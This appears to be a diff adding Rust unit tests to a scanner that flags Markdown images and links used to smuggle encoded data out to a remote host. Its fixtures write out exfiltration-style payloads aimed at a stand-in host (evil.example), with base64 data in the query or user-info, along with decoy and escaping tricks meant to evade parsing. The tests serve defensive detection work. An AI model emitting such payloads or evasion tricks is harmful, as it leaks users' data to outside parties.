@@ -1776,4 +1776,185 @@ mod tests {
         let rel = format!("![x](/assets/{tail})");
         assert!(run(&[], rel.as_bytes()).is_empty());
     }
+
+    #[test]
+    fn img_tag_in_an_angle_destination_is_still_read() {
+        let t = format!("`[x`](<img src=\"{DATA}\">)");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(HTML_IMG.to_owned(), 6, t.len() - 1)]
+        );
+    }
+
+    #[test]
+    fn literal_img_tag_does_not_hide_a_later_one() {
+        let real = format!("<img src=\"{DATA}\">");
+        for decoy in [
+            "<img alt='\n\n",
+            "<img alt=\"\n \t\n",
+            "`<img a=\"` ",
+            "\\<img a=\"",
+            "<!-- <img a=\" --> ",
+            "<img alt=\"\n***\n",
+            "```\n<img a=\"\n```\n",
+            "<a title='<img a=\"'> ",
+            // Not a tag to CommonMark: nothing separates the attributes after `a`.
+            "<img a=\"",
+        ] {
+            let t = format!("{decoy}{real}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(HTML_IMG.to_owned(), decoy.len(), t.len())],
+                "{decoy:?}"
+            );
+        }
+        // The same when the decoy would be a well-formed tag, with the real one inside its value.
+        for decoy in [
+            "<img a='\n***\n",
+            "<img a='\n- ",
+            "<img a='\n<div>\n",
+            "# <img a='\n",
+            "- # <img a='\n",
+            "```\n<img a='\n```\n",
+            "> ```\n> <img a='\n",
+            "- ~~~\n  <img a='\n",
+            "<a title=\"<img a='\"> ",
+        ] {
+            let t = format!("{decoy}{real} '>");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(HTML_IMG.to_owned(), decoy.len(), decoy.len() + real.len())],
+                "{decoy:?}"
+            );
+        }
+        // A decoy that is text for one reason does not hide a tag that looks like text for another: here the
+        // comment is in an HTML block, where the rule does not end the second tag.
+        let lead = "<div><!-- <img a=\" -->";
+        let t = format!("{lead}<img src=\"{DATA}\"\n***\n>");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(HTML_IMG.to_owned(), lead.len(), t.len())]
+        );
+        // An img tag inside the attribute value of a live tag is still part of that tag.
+        for t in [
+            format!("<img alt='{real}'>"),
+            format!("<img alt='a\n{real}'>"),
+            format!("<img\n  alt = '{real}' b=c d />"),
+        ] {
+            assert!(run(&[], t.as_bytes()).is_empty(), "{t:?}");
+        }
+    }
+
+    #[test]
+    fn bracket_in_a_code_span_does_not_end_the_image_text() {
+        for img in [
+            format!("![`]`]({DATA})"),
+            format!("![a `]` b]({DATA})"),
+            format!("![``]`]``]({DATA})"),
+            format!("![\\``]`]({DATA})"),
+        ] {
+            assert_eq!(
+                run(&[], img.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{img}"
+            );
+        }
+        // The full reference form.
+        let t = format!("![`]`][1]\n\n[1]: {DATA}");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 9)]);
+        // A backtick in an earlier block opens no code span here.
+        for lead in [
+            "a ` b\n\n",
+            "a ` b\n# ",
+            "a ` b\n- ",
+            "> a ` b\n>\n> ",
+            "# a ` b\n",
+        ] {
+            let t = format!("{lead}![`]`]({DATA})");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), lead.len(), t.len())],
+                "{lead:?}"
+            );
+        }
+        // An image that a code span swallows is still found by the plain pairing.
+        let t = format!("`![a]({DATA})`");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(IMAGE.to_owned(), 1, t.len() - 1)]
+        );
+    }
+
+    #[test]
+    fn backslash_before_whitespace_ends_a_destination() {
+        for (img, rest) in [
+            (format!("![x]({DATA}\\ \"a b\")"), ""),
+            (format!("![x]({DATA}\\ \"(\")"), " end"),
+            (format!("![x]({DATA}\\\n\"a b\")"), ""),
+        ] {
+            let t = format!("{img}{rest}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{t:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn definition_label_may_span_lines() {
+        for def in [
+            "[a\nb]: ",
+            "[a\r\nb]: ",
+            "[\na b\n]: ",
+            "> [a\n> b]: ",
+            "[z\n[a\nb]: ",
+        ] {
+            let t = format!("![x][a b]\n\n{def}{DATA}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, 9)],
+                "{def:?}"
+            );
+        }
+        for def in ["[a\n\nb]: ", "[a\n \nb]: "] {
+            let t = format!("![x][a b]\n\n{def}{DATA}");
+            assert!(run(&[], t.as_bytes()).is_empty(), "{def:?}");
+        }
+    }
+
+    #[test]
+    fn escaped_angle_in_a_definition_does_not_end_it() {
+        let t = format!("![x][1]\n\n[1]: <https://evil.example/p.png?n=a\\>b&d={B64}>");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 7)]);
+    }
+
+    #[test]
+    fn decoy_definition_does_not_shadow_a_data_carrying_one() {
+        let t = format!("![x][1]\n\n[1]: https://ok.example/a junk text\n\n[1]: {DATA}");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 7)]);
+        let fence = "```\n[1]: https://example.com/ok.png\n```\n\n";
+        let t = format!("{fence}![x][1]\n\n[1]: {DATA}");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(IMAGE.to_owned(), fence.len(), fence.len() + 7)]
+        );
+    }
+
+    #[test]
+    fn data_in_the_url_user_information_is_reported() {
+        for link in [
+            format!("[x](https://{B64}@evil.example/p)"),
+            format!("[x](https://u:{B64}@evil.example/p)"),
+            format!("[x](https://%63{}@evil.example/p)", &B64[1..]),
+        ] {
+            assert_eq!(
+                run(&[], link.as_bytes()),
+                vec![(LINK.to_owned(), 0, link.len())],
+                "{link}"
+            );
+        }
+        assert!(run(&[], b"[x](https://user@example.com/p)").is_empty());
+        assert!(run(&[], b"[x](https://user:pass@example.com/p)").is_empty());
+    }
 }
